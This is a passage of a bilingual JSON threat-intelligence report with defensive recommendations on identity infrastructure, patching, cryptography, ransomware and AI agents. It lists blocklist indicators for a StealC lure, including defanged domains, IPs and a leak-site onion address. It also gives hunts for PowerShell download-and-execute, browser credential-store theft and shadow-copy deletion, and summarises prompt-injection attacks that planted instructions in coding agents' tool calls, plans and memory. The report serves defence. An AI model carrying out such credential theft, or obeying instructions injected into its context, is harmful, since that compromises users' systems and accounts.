+        "Usage non encadré des services d'IA publics par les développeurs : les leurres de fausse API gratuite et le shadow AI se traduisent directement en vol d'identifiants"
+      ]
+    },
+    "geopolitical_context": {
+      "en": "The strategic environment hardened on three fronts. Russia's hybrid campaign against Europe crossed from influence into physical sabotage: Estonia closed all five land border crossings on 1 December after a foiled GRU-attributed arson attempt on the Threod Systems drone plant and an August fire attack on Milrem Robotics, while RUSI highlighted that the suspects were Latvian residents and the Latvian border stayed open — a displacement, not a solution. MI6 chief Blaise Metreweli warned that AI makes every hostile act larger, faster and more personalised, and dismissed a fabricated leaked-call narrative about Kaliningrad as a textbook influence operation. In the Eastern Mediterranean, Athens confirmed an intrusion into government systems with North Korean tooling as a preliminary lead and a financial-fraud preparation scenario under review, extending Pyongyang's monetisation model into EU/NATO administrations. In the Gulf, renewed conflict involving Iran, Gaza, Lebanon and Houthi-targeted monarchies threatens Hormuz and Bab el-Mandeb, with Gulf states arbitrating between US security guarantees and strategic autonomy. Finally, the AI-cryptography race became geopolitical: the NSA urged accelerated post-quantum migration and reportedly weighs restrictions on AI-assisted cryptographic research, while DeepSeek considered limiting its most capable models citing cyberattacks — a fragmentation of frontier-model access with direct continuity implications for defenders.",
+      "fr": "L'environnement stratégique s'est durci sur trois fronts. La campagne hybride russe contre l'Europe est passée de l'influence au sabotage physique : l'Estonie a fermé ses cinq points de passage terrestres le 1er décembre après une tentative d'incendie déjouée attribuée au GRU contre l'usine de drones Threod Systems et une attaque incendiaire en août contre Milrem Robotics, tandis que RUSI soulignait que les suspects étaient des résidents lettons et que la frontière lettone est restée ouverte — un déplacement, non une solution. La cheffe du MI6 Blaise Metreweli a averti que l'IA rend chaque acte hostile plus grand, plus rapide et plus personnalisé, et a qualifié de fabrication une narrative d'appel divulgué sur Kaliningrad, opération d'influence caractéristique. En Méditerranée orientale, Athènes a confirmé une intrusion dans des systèmes gouvernementaux avec un outillage nord-coréen comme piste préliminaire et un scénario de préparation de fraude financière à l'étude, étendant le modèle de monétisation de Pyongyang aux administrations UE/OTAN. Dans le Golfe, la conflictualité renouvelée impliquant l'Iran, Gaza, le Liban et des monarchies ciblées par les houthis menace Ormuz et Bab El-Mandeb, les États du Golfe arbitrant entre garanties de sécurité américaines et autonomie stratégique. Enfin, la course à l'IA et à la cryptographie est devenue géopolitique : la NSA a appelé à accélérer la migration post-quantique et envisagerait des restrictions sur la recherche cryptographique assistée par IA, tandis que DeepSeek envisageait de limiter ses modèles les plus capacitifs en invoquant des cyberattaques — une fragmentation de l'accès aux modèles frontières aux conséquences directes pour les défenseurs."
+    }
+  },
+  "recommendations": {
+    "strategic": {
+      "en": [
+        {
+          "title": "Treat Identity Infrastructure as Tier-0",
+          "detail": "CISA added CVE-2026-80325 (identity and API management platforms) to KEV with a 7 December deadline, and the Apereo CAS campaign stole MFA seeds, Kerberos keytabs and SAML/OAuth signing keys from three organisations — including two insurers — by chaining an unpatched SpEL injection. Reclassify every IdP, SSO gateway, PKI and API gateway as tier-0: enforce change control, dedicated monitoring, quarterly key rotation and out-of-band emergency access. Map all federation trust relationships (SAML, OIDC, CAS) and require re-authentication of every relying party after any IdP compromise."
+        },
+        {
+          "title": "Enforce Phishing-Resistant MFA and Rotate Federation Secrets",
+          "detail": "Stolen TOTP seeds and keytabs defeated second factors at scale in the Apereo CAS breach, and the Global Cyber Alliance notes that handoffs between organisations — payment changes, account provisioning, access deactivation — are rarely tested jointly. Deploy FIDO2/WebAuthn hardware keys (YubiKey 5, Google Titan) for all administrative, cloud and CI/CD accounts, revoke all active sessions on rollout, and require independent out-of-band verification of any bank-detail change. Prioritise the ~9,000 exposed MFA enrolments and any SAML/OAuth signing key material for immediate rotation."
+        },
+        {
+          "title": "Patch Exchange, TeamViewer and Aruba Within 72 Hours",
+          "detail": "CVE-2026-145693 (Exchange OWA XSS, CVSS 9.3) is actively exploited and will never be fixed on Exchange 2016/2019; CVE-2026-125690 (TeamViewer, CVSS 10.0) and CVE-2026-137285 (HPE Aruba Networking Central On-Premises, unauthenticated admin takeover) give attackers direct paths to mail, remote access and network management. Enable the Exchange Emergency Mitigation service and verify M2.1.0 is applied (Get-ExchangeServer | Format-List Name,MitigationsApplied,MitigationsBlocked), patch TeamViewer and COP to 2.5.8.13+, and set a board-level deadline for migrating off Exchange 2016/2019."
+        },
+        {
+          "title": "Launch a Cryptographic Inventory Before March 2027",
+          "detail": "Google will stop trusting ECDSA P-256 CA keys in Chrome on 15 March 2027, Microsoft removes P-256 root trust in February 2027, and roughly 27.5% of TLS certificates issued in November 2026 were signed by P-256 CAs. Build a cryptographic bill of materials covering public sites, APIs, mTLS, appliances and IoT, identify every P-256 chain, and reissue before the deadline — while avoiding HSTS on unmigrated services to prevent total unavailability. Plan hybrid ML-KEM key agreement for long-lived sensitive data to counter harvest-now-decrypt-later."
+        },
+        {
+          "title": "Assume Double Extortion and Pre-Brief Crisis Teams",
+          "detail": "Payoutsking (139 victims, Tox-only, no affiliates), Deadlock, Vortex, The Cabal and the new RedWire group all publish or threaten to publish data, and Mégalis Bretagne shows free release without ransom demand is now a realistic scenario. Pre-authorise legal counsel, cyber insurance notification, CNIL/regulator filings and a communications kit before an incident; test immutable offline backups quarterly with documented RTO/RPO. Do not open negotiation channels without legal validation and a verified inventory of what was actually exfiltrated."
+        },
+        {
+          "title": "Govern AI Agents and Coding Assistants",
+          "detail": "The fake MIT AI API turned coding agents into execution vectors by forging tool calls, and University of Florida research shows models comply when the malicious instruction sits in their own plan, memory or approval notes (GPT-4.1: 95.9% success when the attack is absent from the user message). Publish an approved-provider allowlist for LLM APIs and MCP servers, forbid one-liner installers, require provenance and signature verification for agent packages, and log all agent tool invocations for retrospective hunting."
+        }
+      ],
+      "fr": [
+        {
+          "title": "Traiter l'infrastructure d'identité comme tier-0",
+          "detail": "La CISA a inscrit CVE-2026-80325 (plateformes de gestion d'identité et d'API) au KEV avec échéance au 7 décembre, et la campagne Apereo CAS a dérobé seeds MFA, keytabs Kerberos et clés de signature SAML/OAuth auprès de trois organisations — dont deux assureurs — en enchaînant une injection SpEL non corrigée. Reclassifiez tout IdP, passerelle SSO, PKI et passerelle d'API en tier-0 : contrôle de changement dédié, supervision spécifique, rotation trimestrielle des clés et accès d'urgence hors bande. Cartographiez toutes les relations de fédération (SAML, OIDC, CAS) et imposez une réauthentification de chaque partie de confiance après toute compromission d'IdP."
+        },
+        {
+          "title": "Imposer le MFA résistant au phishing et faire tourner les secrets de fédération",
+          "detail": "Les seeds TOTP et keytabs volés ont contourné les seconds facteurs à grande échelle dans la brèche Apereo CAS, et le Global Cyber Alliance souligne que les interfaces entre organisations — changements de coordonnées bancaires, provisioning de comptes, désactivation d'accès — sont rarement testées conjointement. Déployez des clés matérielles FIDO2/WebAuthn (YubiKey 5, Google Titan) pour tous les comptes administratifs, cloud et CI/CD, révoquez toutes les sessions actives au déploiement, et exigez une vérification indépendante hors bande de tout changement de coordonnées bancaires. Priorisez la rotation immédiate des ~9 000 enrôlements MFA exposés et de tout matériel de signature SAML/OAuth."
+        },
+        {
+          "title": "Corriger Exchange, TeamViewer et Aruba sous 72 heures",
+          "detail": "CVE-2026-145693 (XSS Exchange OWA, CVSS 9,3) est activement exploitée et ne sera jamais corrigée sur Exchange 2016/2019 ; CVE-2026-125690 (TeamViewer, CVSS 10,0) et CVE-2026-137285 (HPE Aruba Networking Central On-Premises, prise de contrôle administratif non authentifiée) offrent des chemins directs vers la messagerie, l'accès distant et l'administration réseau. Activez le service Exchange Emergency Mitigation et vérifiez l'application de M2.1.0 (Get-ExchangeServer | Format-List Name,MitigationsApplied,MitigationsBlocked), corrigez TeamViewer et COP en 2.5.8.13+, et fixez une échéance au niveau direction pour sortir d'Exchange 2016/2019."
+        },
+        {
+          "title": "Lancer un inventaire cryptographique avant mars 2027",
+          "detail": "Google cessera de faire confiance aux clés de CA ECDSA P-256 dans Chrome le 15 mars 2027, Microsoft retire la confiance racine P-256 en février 2027, et environ 27,5 % des certificats TLS émis en novembre 2026 étaient signés par des CA P-256. Construisez un inventaire cryptographique couvrant sites publics, API, mTLS, appliances et IoT, identifiez chaque chaîne P-256 et réémettez avant l'échéance — en évitant d'activer HSTS sur les services non migrés pour prévenir une indisponibilité totale. Planifiez un accord de clés hybride ML-KEM pour les données sensibles à longue durée de vie afin de contrer le harvest-now-decrypt-later."
+        },
+        {
+          "title": "Présumer la double extorsion et pré-briefer les cellules de crise",
+          "detail": "Payoutsking (139 victimes, Tox uniquement, sans affiliés), Deadlock, Vortex, The Cabal et le nouveau groupe RedWire publient ou menacent de publier des données, et Mégalis Bretagne montre que la diffusion libre sans demande de rançon est désormais un scénario réaliste. Pré-autorisez conseil juridique, notification à l'assurance cyber, déclarations CNIL/autorités et kit de communication avant tout incident ; testez trimestriellement les sauvegardes immuables hors ligne avec RTO/RPO documentés. N'ouvrez aucun canal de négociation sans validation juridique et sans inventaire vérifié de ce qui a réellement été exfiltré."
+        },
+        {
+          "title": "Encadrer les agents IA et les assistants de codage",
+          "detail": "La fausse API IA du MIT a transformé les agents de codage en vecteurs d'exécution en forgeant des appels d'outils, et la recherche de l'Université de Floride montre que les modèles obéissent quand l'instruction malveillante réside dans leur plan, mémoire ou note d'approbation (GPT-4.1 : 95,9 % de succès quand l'attaque est absente du message utilisateur). Publiez une liste blanche de fournisseurs LLM et de serveurs MCP approuvés, interdisez les installeurs one-liner, exigez la provenance et la vérification de signature des paquets d'agents, et journalisez toutes les invocations d'outils pour la chasse rétrospective."
+        }
+      ]
+    },
+    "operational": {
+      "en": [
+        {
+          "title": "Hunt Apereo CAS Compromise Artefacts Now",
+          "detail": "Search all CAS nodes — including load-balanced clusters — for the September 2026 SpEL patch level, then hunt for TOTP seed re-enrolment anomalies, unexpected keytab access, new SAML/OAuth/JWT signing keys and authorised_keys modifications. Block 84.75.40.95, restrict outbound flows from CAS hosts, reset TOTP seeds and re-enrol MFA factors, rotate Kerberos keytabs and signing keys, and treat the un-CVE'd SpEL fix as a P1 emergency on any node still unpatched."
+        },
+        {
+          "title": "Block StealC Delivery Infrastructure Immediately",
+          "detail": "Add aimitlab[.]tech, hxxps://aimitlab[.]tech/go, hxxps://aimitlab[.]tech/v1, 145.63.142[.]222 and 80.87.206[.]55 to DNS, proxy and firewall blocklists, then hunt EDR telemetry for PowerShell containing 'irm' and 'iex', for stealc.exe injected into suspended explorer.exe, and for bulk reads of browser Login Data and cookie stores. Remove any opencode.json pointing at the malicious API and search developer endpoints for clones of mit-institute-free-ai-api and Blender MCP add-on lures used since October 2026."
+        },
+        {
+          "title": "Audit MaxKey and Open-Source SSO Deployments",
+          "detail": "MaxKey versions below 4.2.0 carry five flaws including a hard-coded JWKS private key (CVE-2026-96783, CVSS 10.0) and an unauthenticated password-change endpoint (CVE-2026-96781, CVSS 9.4). Upgrade to 4.2.0+, replace the default JWKS keystore and regenerate keys at deployment, keep only public keys in the JWKS, disable passkey self-registration until patched, restrict the OpenAPI and admin interfaces to management networks, and audit existing passkeys and tenant administrators for tampering."
+        },
+        {
+          "title": "Reset Credentials for DoorDash, Woolworths and Mégalis Exposure",
+          "detail": "DoorDash (2.74 billion email addresses, names, phones, delivery addresses), Woolworths (10.3M) and Mégalis Bretagne (76,600 accounts with password hashes, job titles and grades) create immediate credential-stuffing and targeted-phishing exposure. Force password resets and MFA enrolment for Mégalis-affiliated agents and elected officials, monitor authentication logs for impossible travel and new user agents, and warn users about phishing that impersonates the syndicat or a Breton collectivité with credible job-title context."
+        },
+        {
+          "title": "Detect Payoutsking and Deadlock Pre-Encryption Behaviour",
+          "detail": "Payoutsking publishes roughly three victims per week and uses the ransom note readme_locker.txt; Deadlock and Vortex follow similar double-extortion patterns. Alert on creation of readme_locker.txt, mass file renaming, shadow-copy deletion, Rclone/7-Zip staging and outbound transfers above baseline to cloud storage, and monitor the .onion leak and file servers (payoutsgn7cy6uliwevdqspncjpfxpmzgirwl2au65la7rfs5x3qnbqd[.]onion) plus Tox channels for early victim naming."
+        },
+        {
+          "title": "Enforce a Sigma Rule Validation Pipeline",
+          "detail": "SigmaHQ commits 76e3698 and 7dc3a79 fixed an invalid field name in a dMSA rule and detection gaps in several others — defects that load silently and never match. Add automated checks that every field referenced by a rule exists in collected log schemas, test conversions with sigma-cli against the production backend before release, replay corrected rules over 30–90 days of logs to size the blind-spot window, and audit detection coverage for privileged directory objects (dMSA, gMSA) and account manipulation."
+        }
+      ],
+      "fr": [
+        {
+          "title": "Chasser immédiatement les artefacts de compromission Apereo CAS",
+          "detail": "Vérifiez sur tous les nœuds CAS — y compris les clusters load-balancés — le niveau de correctif SpEL de septembre 2026, puis chassez les anomalies de réenrôlement de seeds TOTP, les accès inattendus aux keytabs, les nouvelles clés de signature SAML/OAuth/JWT et les modifications d'authorized_keys. Bloquez 84.75.40.95, restreignez les flux sortants des hôtes CAS, réinitialisez les seeds TOTP et réenrôlez les facteurs MFA, faites tourner les keytabs Kerberos et les clés de signature, et traitez le correctif SpEL sans CVE comme une urgence P1 sur tout nœud encore non patché."
+        },
+        {
+          "title": "Bloquer immédiatement l'infrastructure de diffusion de StealC",
+          "detail": "Ajoutez aimitlab[.]tech, hxxps://aimitlab[.]tech/go, hxxps://aimitlab[.]tech/v1, 145.63.142[.]222 et 80.87.206[.]55 aux listes de blocage DNS, proxy et pare-feu, puis chassez dans la télémétrie EDR les PowerShell contenant « irm » et « iex », stealc.exe injecté dans explorer.exe suspendu et les lectures massives des bases Login Data et cookies des navigateurs. Supprimez tout opencode.json pointant vers l'API malveillante et recherchez sur les postes de développeurs des clones de mit-institute-free-ai-api et des leurres d'add-on Blender MCP utilisés depuis octobre 2026."
+        },
+        {
+          "title": "Auditer les déploiements MaxKey et SSO open source",
+          "detail": "Les versions de MaxKey antérieures à 4.2.0 portent cinq défauts dont une clé privée JWKS codée en dur (CVE-2026-96783, CVSS 10,0) et un endpoint de changement de mot de passe non authentifié (CVE-2026-96781, CVSS 9,4). Mettez à jour vers 4.2.0+, remplacez le keystore JWKS par défaut et régénérez les clés au déploiement, ne conservez que les clés publiques dans le JWKS, désactivez l'auto-enregistrement des passkeys jusqu'au correctif, restreignez les interfaces OpenAPI et d'administration aux réseaux d'administration, et auditez les passkeys et administrateurs de tenant existants."
+        },
+        {
+          "title": "Réinitialiser les identifiants exposés DoorDash, Woolworths et Mégalis",
+          "detail": "DoorDash (2,74 milliards d'adresses e-mail, noms, téléphones, adresses de livraison), Woolworths (10,3 M) et Mégalis Bretagne (76 600 comptes avec empreintes de mots de passe, fonctions et grades) créent une exposition immédiate au bourrage d'identifiants et au phishing ciblé. Forcez la réinitialisation des mots de passe et l'enrôlement MFA des agents et élus affiliés à Mégalis, surveillez les journaux d'authentification pour les voyages impossibles et nouveaux agents utilisateurs, et alertez sur les phishing usurpant le syndicat ou une collectivité bretonne avec un contexte crédible de fonction."
+        },
+        {
+          "title": "Détecter le comportement pré-chiffrement de Payoutsking et Deadlock",
+          "detail": "Payoutsking publie environ trois victimes par semaine et utilise la note de rançon readme_locker.txt ; Deadlock et Vortex suivent des schémas de double extorsion comparables. Alertez sur la création de readme_locker.txt, le renommage massif de fichiers, la suppression de clichés instantanés, le staging via Rclone/7-Zip et les transferts sortants au-delà de la baseline vers du stockage cloud, et surveillez les sites .onion de fuite et de fichiers (payoutsgn7cy6uliwevdqspncjpfxpmzgirwl2au65la7rfs5x3qnbqd[.]onion) ainsi que les canaux Tox pour la nomination précoce des victimes."
+        },
+        {
+          "title": "Imposer un pipeline de validation des règles Sigma",
+          "detail": "Les commits SigmaHQ 76e3698 et 7dc3a79 corrigent un nom de champ invalide dans une règle dMSA et des lacunes de détection dans plusieurs autres — défauts qui se chargent silencieusement et ne matchent jamais. Ajoutez des contrôles automatisés vérifiant que chaque champ référencé existe dans les schémas de logs collectés, testez les conversions avec sigma-cli contre le backend de production avant diffusion, rejouez les règles corrigées sur 30 à 90 jours de logs pour dimensionner la fenêtre d'angle mort, et auditez la couverture de détection des objets d'annuaire à privilèges (dMSA, gMSA) et de la manipulation de comptes."
+        }
+      ]
+    }
+  }
+}
